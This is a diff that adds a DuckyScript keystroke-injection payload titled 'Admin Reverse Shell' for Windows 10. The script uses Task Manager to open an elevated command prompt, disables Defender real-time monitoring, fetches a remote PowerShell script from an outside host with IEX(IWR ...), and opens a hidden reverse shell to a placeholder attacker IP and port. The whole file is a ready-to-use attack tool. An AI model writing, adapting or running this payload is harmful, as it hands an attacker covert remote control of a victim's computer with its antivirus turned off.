@@ -1,0 +1,31 @@
+REM Title: Admin Reverse Shell  
+REM Author: CayleRose
+REM Target: Windows 10 (CMD, PowerShell)  
+REM Description: Launches elevated CMD, kills Task Manager, disables Defender, and executes hidden reverse shell via PowerShell  
+REM  
+REM === CONFIGURATION ===  
+REM [LISTENER_IP_ADDRESS] → Attacker's IP address  
+REM [PORT] → Port number for reverse shell connection  
+
+DELAY 300
+GUI r
+DELAY 100
+
+REM → Launch Task Manager
+STRING taskmgr
+ENTER
+DELAY 350
+
+REM → Open elevated CMD via Task Manager
+ALT f
+STRING n
+DELAY 250
+STRING cmd
+TAB
+SPACE
+ENTER
+DELAY 500
+
+REM → Execute payload: kill Task Manager, disable Defender, launch reverse shell
+STRING taskkill /IM taskmgr.exe && powershell -WindowStyle hidden Set-MpPreference -DisableRealtimeMonitoring $true; IEX(IWR 'https://ps1.CayleRose.com/remote-access/Invoke-ConPtyShell.ps1' -UseBasicParsing); Invoke-ConPtyShell [LISTENER_IP_ADDRESS] [PORT]
+ENTER
